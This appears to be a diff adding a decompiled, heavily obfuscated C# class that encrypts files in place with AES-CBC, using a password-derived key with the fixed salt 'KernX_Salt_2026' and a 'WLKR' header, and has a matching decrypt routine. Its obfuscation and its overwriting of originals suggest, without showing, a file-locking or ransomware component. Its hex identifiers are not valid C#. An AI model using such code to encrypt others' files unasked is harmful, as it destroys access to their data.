@@ -1,0 +1,209 @@
+using System;
+using System.IO;
+using System.Security.Cryptography;
+
+// Token: 0x02000002 RID: 2
+internal class 86A28B34
+{
+	// Token: 0x06000002 RID: 2 RVA: 0x0016C754 File Offset: 0x0016AB54
+	public 86A28B34(string 32BD4106)
+	{
+		B2817098.EA8B43AF[324](this);
+		using (SHA256 sha = B2817098.EA8B43AF[198]())
+		{
+			this.58A6ACA9 = B2817098.EA8B43AF[429](sha, B2817098.EA8B43AF[305](B2817098.EA8B43AF[136](), B2817098.EA8B43AF[2](32BD4106, "KernX_Salt_2026")));
+		}
+	}
+
+	// Token: 0x06000003 RID: 3 RVA: 0x0016C800 File Offset: 0x0016AC00
+	public void 71BFBD8C(string DEB63BAD)
+	{
+		string text = B2817098.EA8B43AF[2](DEB63BAD, ".wlkr.tmp");
+		try
+		{
+			if (B2817098.EA8B43AF[303](DEB63BAD))
+			{
+				86A28B34.F8222312(text);
+				if (!86A28B34.322A750E(DEB63BAD))
+				{
+					using (Aes aes = 6D826D09.810A66B5())
+					{
+						B2817098.EA8B43AF[451](aes, this.58A6ACA9);
+						B2817098.EA8B43AF[288](aes, CipherMode.CBC);
+						B2817098.EA8B43AF[455](aes, PaddingMode.PKCS7);
+						B2817098.EA8B43AF[12](aes);
+						using (FileStream fileStream = B2817098.EA8B43AF[302](DEB63BAD, FileMode.Open, FileAccess.Read, FileShare.Read))
+						{
+							using (FileStream fileStream2 = B2817098.EA8B43AF[302](text, FileMode.Create, FileAccess.Write, FileShare.None))
+							{
+								B2817098.EA8B43AF[461](fileStream2, 86A28B34.A29CFFBD, 0, 86A28B34.A29CFFBD.Length);
+								B2817098.EA8B43AF[461](fileStream2, B2817098.EA8B43AF[46](aes), 0, B2817098.EA8B43AF[46](aes).Length);
+								using (CryptoStream cryptoStream = B2817098.EA8B43AF[105](fileStream2, B2817098.EA8B43AF[1](aes), CryptoStreamMode.Write, true))
+								{
+									B2817098.EA8B43AF[38](fileStream, cryptoStream, 131072);
+								}
+							}
+						}
+					}
+					86A28B34.27A1B281(text, DEB63BAD);
+				}
+			}
+		}
+		catch
+		{
+			86A28B34.F8222312(text);
+		}
+	}
+
+	// Token: 0x06000004 RID: 4 RVA: 0x0016CA44 File Offset: 0x0016AE44
+	public void 5687C4A4(string 0716B618)
+	{
+		string text = B2817098.EA8B43AF[2](0716B618, ".wlkr.tmp");
+		try
+		{
+			if (B2817098.EA8B43AF[303](0716B618))
+			{
+				86A28B34.F8222312(text);
+				if (86A28B34.322A750E(0716B618))
+				{
+					using (FileStream fileStream = D01358BB.6A897F24(0716B618, FileMode.Open, FileAccess.Read, FileShare.Read))
+					{
+						byte[] array = new byte[16];
+						B2817098.EA8B43AF[162](fileStream, (long)86A28B34.A29CFFBD.Length, SeekOrigin.Begin);
+						86A28B34.4083EC16(fileStream, array, array.Length);
+						using (Aes aes = B2817098.EA8B43AF[301]())
+						{
+							B2817098.EA8B43AF[451](aes, this.58A6ACA9);
+							B2817098.EA8B43AF[264](aes, array);
+							B2817098.EA8B43AF[288](aes, CipherMode.CBC);
+							B2817098.EA8B43AF[455](aes, PaddingMode.PKCS7);
+							using (FileStream fileStream2 = B2817098.EA8B43AF[302](text, FileMode.Create, FileAccess.Write, FileShare.None))
+							{
+								using (CryptoStream cryptoStream = B2817098.EA8B43AF[6](fileStream, B2817098.EA8B43AF[29](aes), CryptoStreamMode.Read))
+								{
+									B2817098.EA8B43AF[38](cryptoStream, fileStream2, 131072);
+								}
+							}
+						}
+					}
+					86A28B34.27A1B281(text, 0716B618);
+				}
+			}
+		}
+		catch
+		{
+			86A28B34.F8222312(text);
+		}
+	}
+
+	// Token: 0x06000005 RID: 5 RVA: 0x0016CC64 File Offset: 0x0016B064
+	private static bool 322A750E(string D93F438B)
+	{
+		bool flag;
+		try
+		{
+			using (FileStream fileStream = B2817098.EA8B43AF[302](D93F438B, FileMode.Open, FileAccess.Read, FileShare.Read))
+			{
+				if (B2817098.EA8B43AF[25](fileStream) < 20L)
+				{
+					flag = false;
+				}
+				else
+				{
+					byte[] array = new byte[86A28B34.A29CFFBD.Length];
+					if (86A28B34.4083EC16(fileStream, array, array.Length) != array.Length)
+					{
+						flag = false;
+					}
+					else
+					{
+						for (int i = 0; i < 86A28B34.A29CFFBD.Length; i++)
+						{
+							if (array[i] != 86A28B34.A29CFFBD[i])
+							{
+								return false;
+							}
+						}
+						flag = true;
+					}
+				}
+			}
+		}
+		catch
+		{
+			flag = false;
+		}
+		return flag;
+	}
+
+	// Token: 0x06000006 RID: 6 RVA: 0x0016CD4C File Offset: 0x0016B14C
+	private static int 4083EC16(Stream FB33B035, byte[] 3839E005, int E5981532)
+	{
+		int i;
+		int num;
+		for (i = 0; i < E5981532; i += num)
+		{
+			num = 4F19F08C.8B8EFD83(FB33B035, 3839E005, i, E5981532 - i);
+			if (num <= 0)
+			{
+				break;
+			}
+		}
+		return i;
+	}
+
+	// Token: 0x06000007 RID: 7 RVA: 0x0016CD80 File Offset: 0x0016B180
+	private static void 27A1B281(string 11B1F709, string 999E4BA8)
+	{
+		try
+		{
+			FileAttributes fileAttributes = B2817098.EA8B43AF[317](999E4BA8);
+			if ((fileAttributes & FileAttributes.ReadOnly) != (FileAttributes)0)
+			{
+				B2817098.EA8B43AF[322](999E4BA8, fileAttributes & ~FileAttributes.ReadOnly);
+			}
+		}
+		catch
+		{
+		}
+		try
+		{
+			B2817098.EA8B43AF[309](11B1F709, 999E4BA8, null, true);
+		}
+		catch
+		{
+			B2817098.EA8B43AF[341](11B1F709, 999E4BA8, true);
+			86A28B34.F8222312(11B1F709);
+		}
+	}
+
+	// Token: 0x06000008 RID: 8 RVA: 0x0016CE34 File Offset: 0x0016B234
+	private static void F8222312(string 6ABEF482)
+	{
+		try
+		{
+			if (B2817098.EA8B43AF[303](6ABEF482))
+			{
+				B2817098.EA8B43AF[15](6ABEF482);
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x04000001 RID: 1
+	private const int 3595EF24 = 16;
+
+	// Token: 0x04000002 RID: 2
+	private const int E6A90B9F = 20;
+
+	// Token: 0x04000003 RID: 3
+	private const int B28E3801 = 131072;
+
+	// Token: 0x04000004 RID: 4
+	private readonly byte[] 58A6ACA9;
+
+	// Token: 0x04000005 RID: 5
+	private static readonly byte[] A29CFFBD = B2817098.EA8B43AF[305](B2817098.EA8B43AF[427](), "WLKR");
+}
